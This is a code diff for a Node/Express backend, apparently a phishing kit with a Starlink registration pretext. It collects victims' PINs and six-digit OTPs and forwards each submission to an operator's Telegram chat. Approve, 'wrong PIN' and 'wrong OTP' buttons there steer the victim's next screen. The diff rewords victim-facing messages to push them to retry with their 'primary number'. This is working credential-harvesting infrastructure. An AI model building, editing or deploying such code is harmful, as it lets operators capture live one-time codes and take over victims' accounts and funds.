@@ -64,7 +64,7 @@ const firstKeyboard = id => ({ inline_keyboard: [
 const secondKeyboard = id => ({ inline_keyboard: [
   [{ text: "✓ APPROVED", callback_data: `s:approve:${id}` }],
   [{ text: "⚠ WRONG PIN", callback_data: `s:wrong_code1:${id}` }, { text: "⚠ WRONG OTP", callback_data: `s:wrong_code2:${id}` }],
-  [{ text: "✕ OTP IN EMAIL", callback_data: `s:invalid_code2:${id}` }]
+  [{ text: "✕ USE YOUR PRIMARY NUMBER", callback_data: `s:invalid_code2:${id}` }]
 ] });
 
 async function initializeDatabase() {
@@ -136,12 +136,12 @@ app.post("/api/code1-resubmit", async (req, res) => {
 app.post("/api/second-submit", async (req, res) => {
   try {
     const { applicationId, code2 } = req.body || {};
-    if (typeof applicationId !== "string" || typeof code2 !== "string" || !/^\d{6}$/.test(code2)) return res.status(400).json({ error: "OTP must contain six digits." });
+    if (typeof applicationId !== "string" || typeof code2 !== "string" || !/^\d{6}$/.test(code2)) return res.status(400).json({ error: "CODE must contain six digits." });
     const found = await pool.query("SELECT * FROM starlink_applications WHERE public_token=$1", [applicationId]);
     if (!found.rowCount) return res.status(404).json({ error: "Registration session not found." });
     const row = found.rows[0];
     if (row.first_status !== "approved") return res.status(409).json({ error: "First verification has not been approved." });
-    if (["approved", "invalid_code2"].includes(row.second_status)) return res.status(409).json({ error: "Your request can no longer be submitted request again." });
+    if (["approved", "invalid_code2"].includes(row.second_status)) return res.status(409).json({ error: "Your request can no longer be submitted START requesT WITH PRIMARY NUMBER." });
     await pool.query("UPDATE starlink_applications SET code2=$1,second_status='pending',updated_at=NOW() WHERE id=$2", [code2, row.id]);
     const sent = await telegram("sendMessage", { chat_id: ADMIN, text: secondMessage({ ...row, code2 }), parse_mode: "HTML", reply_markup: secondKeyboard(row.id) });
     await pool.query("UPDATE starlink_applications SET second_message_id=$1,updated_at=NOW() WHERE id=$2", [sent.message_id, row.id]);
@@ -185,7 +185,7 @@ async function handleAdminDecision(query) {
   await pool.query("UPDATE starlink_applications SET first_status=$1,second_status=$2,updated_at=NOW() WHERE id=$3", [firstStatus, secondStatus, id]);
   const decision = stage === "f"
     ? (action === "approve" ? "✅ <b>APPROVED</b> ➡️ <b>NEXT: OTP</b>" : action === "reject" ? "❌ <b>REJECTED</b>" : action === "invalid_code1" ? "❌ <b>INVALID PIN</b>" : "⚠️ <b>WRONG PIN</b>")
-    : (action === "approve" ? "✅ <b>APPROVED</b>" : action === "wrong_code1" ? "⚠️ <b>WRONG PIN</b>" : action === "wrong_code2" ? "⚠️ <b>WRONG OTP</b>" : "❌ <b>OTP SEND TO EMAIL</b>");
+    : (action === "approve" ? "✅ <b>APPROVED</b>" : action === "wrong_code1" ? "⚠️ <b>WRONG PIN</b>" : action === "wrong_code2" ? "⚠️ <b>WRONG OTP</b>" : "❌ <b>ASKED TO START AGAIN</b>");
   // Edit the original Telegram message in place: retain every submitted field,
   // add the decision clearly at the bottom, and remove the action buttons.
   const submittedDetails = stage === "f" ? firstMessage(row) : secondMessage(row);
